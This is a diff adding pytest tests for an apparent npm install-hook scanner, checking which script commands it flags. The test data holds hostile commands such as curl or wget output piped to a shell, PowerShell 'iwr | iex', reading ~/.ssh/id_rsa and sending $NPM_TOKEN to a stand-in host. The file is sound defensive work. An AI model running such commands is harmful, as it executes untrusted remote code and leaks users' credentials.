@@ -1,0 +1,217 @@
+import json
+
+import pytest
+
+from boomstack.features.schema import (
+    KIND_HOOK,
+    KIND_IMPLICIT_GYP,
+    KIND_SCRIPT_ENCODED,
+    KIND_SCRIPT_INLINE,
+    KIND_SCRIPT_IP,
+    KIND_SCRIPT_NETWORK,
+    KIND_SCRIPT_REMOTE_EXEC,
+    KIND_SCRIPT_RUNS_EXTERNAL,
+    KIND_SCRIPT_RUNS_FILE,
+    KIND_SCRIPT_RUNS_JS,
+    KIND_SCRIPT_RUNS_UNREADABLE,
+    KIND_SCRIPT_SECRETS,
+    KIND_SCRIPT_SENSITIVE_PATH,
+    KIND_SCRIPT_URL,
+)
+from boomstack.features.scripts import analyse_scripts, hook_line, resolve_script_file
+
+# Archive path -> text, as extraction passes it; None means the file was not read.
+JS = {
+    "package/install.js": "// install\n",
+    "package/lib/setup.cjs": "// setup\n",
+    "package/tools/index.js": "// tools\n",
+}
+
+
+def kinds(scripts, js=JS, gyp=False):
+    manifest = {"name": "x", "version": "1.0.0", "scripts": scripts}
+    text = json.dumps(manifest, indent=2)
+    return {
+        o.kind for o in analyse_scripts(manifest, text, "package/package.json", "package", js, gyp)
+    }
+
+
+@pytest.mark.parametrize(
+    ("command", "expected"),
+    [
+        ("curl -s http://192.0.2.1/x.sh | sh", {KIND_SCRIPT_NETWORK, KIND_SCRIPT_REMOTE_EXEC}),
+        ("wget -qO- https://example.test/a | bash", {KIND_SCRIPT_NETWORK, KIND_SCRIPT_REMOTE_EXEC}),
+        ('sh -c "$(curl -fsSL https://example.test/i)"', {KIND_SCRIPT_REMOTE_EXEC}),
+        ("iwr https://example.test/a.ps1 | iex", {KIND_SCRIPT_REMOTE_EXEC}),
+        ("node -e \"require('x')\"", {KIND_SCRIPT_INLINE}),
+        ("echo aGVsbG8gd29ybGQgZnJvbSBhIHRlc3Q= | base64 -d", {KIND_SCRIPT_ENCODED}),
+        ("cat ~/.ssh/id_rsa", {KIND_SCRIPT_SENSITIVE_PATH}),
+        ("curl -d $NPM_TOKEN https://example.test", {KIND_SCRIPT_SECRETS}),
+        ("printenv > out.txt", {KIND_SCRIPT_SECRETS}),
+        ("ping 192.0.2.7", {KIND_SCRIPT_IP}),
+    ],
+)
+def test_patterns_fire(command, expected):
+    assert expected <= kinds({"postinstall": command})
+
+
+@pytest.mark.parametrize(
+    "command",
+    [
+        "node-gyp rebuild",
+        "node install.js",
+        "echo see https://example.test for docs",  # a URL alone is not a download
+        "node scripts/eval.js",  # "eval" in a file name is not shell eval
+        "tsc -p .",
+    ],
+)
+def test_near_misses_are_not_dangerous(command):
+    found = kinds({"install": command})
+    dangerous = {
+        KIND_SCRIPT_NETWORK,
+        KIND_SCRIPT_REMOTE_EXEC,
+        KIND_SCRIPT_INLINE,
+        KIND_SCRIPT_SECRETS,
+        KIND_SCRIPT_ENCODED,
+    }
+    assert not found & dangerous
+    assert KIND_HOOK in found
+
+
+def test_url_alone_is_recorded_but_is_not_a_download():
+    found = kinds({"postinstall": "echo https://example.test"})
+    assert KIND_SCRIPT_URL in found
+    assert KIND_SCRIPT_NETWORK not in found
+
+
+def test_download_piped_to_a_file_is_not_remote_exec():
+    found = kinds({"postinstall": "curl -o out.tgz https://example.test/a.tgz"})
+    assert KIND_SCRIPT_NETWORK in found
+    assert KIND_SCRIPT_REMOTE_EXEC not in found
+
+
+def test_only_install_hooks_count():
+    assert kinds({"test": "curl x | sh", "prepare": "node -e 1", "build": "tsc"}) == set()
+
+
+def test_non_string_scripts_are_ignored():
+    manifest = {"scripts": {"postinstall": ["curl", "x"]}}
+    assert analyse_scripts(manifest, "{}", "package/package.json", "package", JS, False) == []
+    assert (
+        analyse_scripts({"scripts": "x"}, "{}", "package/package.json", "package", JS, False) == []
+    )
+
+
+@pytest.mark.parametrize(
+    ("command", "target"),
+    [
+        ("node install.js", "package/install.js"),
+        ("node ./install", "package/install.js"),
+        ("node --no-warnings lib/setup.cjs", "package/lib/setup.cjs"),
+        ("node tools", "package/tools/index.js"),
+        ("node.exe install.js && echo done", "package/install.js"),
+    ],
+)
+def test_hook_run_files_are_resolved(command, target):
+    manifest = {"scripts": {"postinstall": command}}
+    observations = analyse_scripts(manifest, "", "package/package.json", "package", JS, False)
+    runs = [o for o in observations if o.kind == KIND_SCRIPT_RUNS_JS]
+    assert [o.path for o in runs] == [target]
+    assert runs[0].in_script
+
+
+@pytest.mark.parametrize("argument", ["../outside.js", "/etc/x.js", "C:/x.js", "missing.js"])
+def test_hook_files_outside_the_package_are_not_followed(argument):
+    assert resolve_script_file("package", argument, {**JS, "outside.js": ""}) is None
+
+
+def test_binding_gyp_without_install_hooks_is_an_implicit_hook():
+    assert KIND_IMPLICIT_GYP in kinds({}, gyp=True)
+    assert KIND_IMPLICIT_GYP in kinds({"postinstall": "echo hi"}, gyp=True)
+    assert KIND_IMPLICIT_GYP not in kinds({"install": "node-gyp rebuild"}, gyp=True)
+
+
+def test_hook_line_points_at_the_last_scripts_entry():
+    text = (
+        '{\n  "description": "\\"postinstall\\": x",\n'
+        '  "scripts": {\n    "postinstall": "a"\n  }\n}'
+    )
+    assert hook_line(text, "postinstall") == 4
+    assert hook_line("{}", "postinstall") == 0
+
+
+def observe(scripts, files):
+    manifest = {"name": "x", "version": "1.0.0", "scripts": scripts}
+    text = json.dumps(manifest, indent=2)
+    return analyse_scripts(manifest, text, "package/package.json", "package", files, False)
+
+
+def test_node_runs_a_file_of_any_extension():
+    # node executes payload.dat as JavaScript, so it must be analysed as JavaScript.
+    observations = observe({"postinstall": "node payload.dat"}, {"package/payload.dat": "1;"})
+    assert [o.path for o in observations if o.kind == KIND_SCRIPT_RUNS_JS] == [
+        "package/payload.dat"
+    ]
+
+
+@pytest.mark.parametrize(
+    "command",
+    [
+        "sh setup.sh",
+        "bash ./setup.sh",
+        "/bin/sh setup.sh",
+        "./setup.sh",
+        "cmd /c setup.sh",
+        "powershell -ExecutionPolicy Bypass -File setup.sh",
+        "python3 setup.sh",
+        "npm run setup",
+        "yarn setup",
+        "sh -c 'sh setup.sh'",
+    ],
+)
+def test_script_files_and_npm_scripts_run_by_a_hook_are_followed(command):
+    script = "#!/bin/sh\n# fetch the helper\ncurl -s https://example.test/x | sh\n"
+    observations = observe(
+        {"postinstall": command, "setup": "sh setup.sh"}, {"package/setup.sh": script}
+    )
+    (remote,) = [o for o in observations if o.kind == KIND_SCRIPT_REMOTE_EXEC]
+    assert (remote.path, remote.line, remote.in_script) == ("package/setup.sh", 3, True)
+    assert "package/setup.sh" in {o.path for o in observations if o.kind == KIND_SCRIPT_RUNS_FILE}
+
+
+def test_node_calls_inside_a_followed_script_are_followed():
+    files = {"package/setup.sh": "node lib/real.js\n", "package/lib/real.js": "1;"}
+    observations = observe({"install": "sh setup.sh"}, files)
+    assert "package/lib/real.js" in {o.path for o in observations if o.kind == KIND_SCRIPT_RUNS_JS}
+
+
+def test_a_hook_that_runs_an_unread_file_is_reported():
+    observations = observe({"postinstall": "node bin/run"}, {"package/bin/run": None})
+    (unread,) = [o for o in observations if o.kind == KIND_SCRIPT_RUNS_UNREADABLE]
+    assert (unread.path, unread.detail) == ("package/package.json", "package/bin/run")
+
+
+@pytest.mark.parametrize(
+    "command",
+    ["node ../../evil.js", "node /tmp/x.js", "sh node_modules/dep/x.sh", "./missing.sh"],
+)
+def test_a_hook_that_runs_code_outside_the_package_is_reported(command):
+    found = {o.kind for o in observe({"postinstall": command}, JS)}
+    assert KIND_SCRIPT_RUNS_EXTERNAL in found
+
+
+@pytest.mark.parametrize("command", ["node-gyp rebuild", "node install.js", "tsc -p .", "echo ok"])
+def test_ordinary_hooks_are_not_reported_as_unscanned(command):
+    found = {o.kind for o in observe({"install": command}, JS)}
+    assert not found & {KIND_SCRIPT_RUNS_UNREADABLE, KIND_SCRIPT_RUNS_EXTERNAL}
+
+
+def test_npm_scripts_that_call_each_other_terminate():
+    scripts = {"postinstall": "npm run a", "a": "npm run b", "b": "npm run a && node install.js"}
+    observations = observe(scripts, JS)
+    assert "package/install.js" in {o.path for o in observations if o.kind == KIND_SCRIPT_RUNS_JS}
+
+
+def test_deeply_nested_shell_commands_do_not_recurse_without_bound():
+    command = "sh -c " * 5000 + "node install.js"
+    observe({"postinstall": command}, JS)  # must return, not raise RecursionError
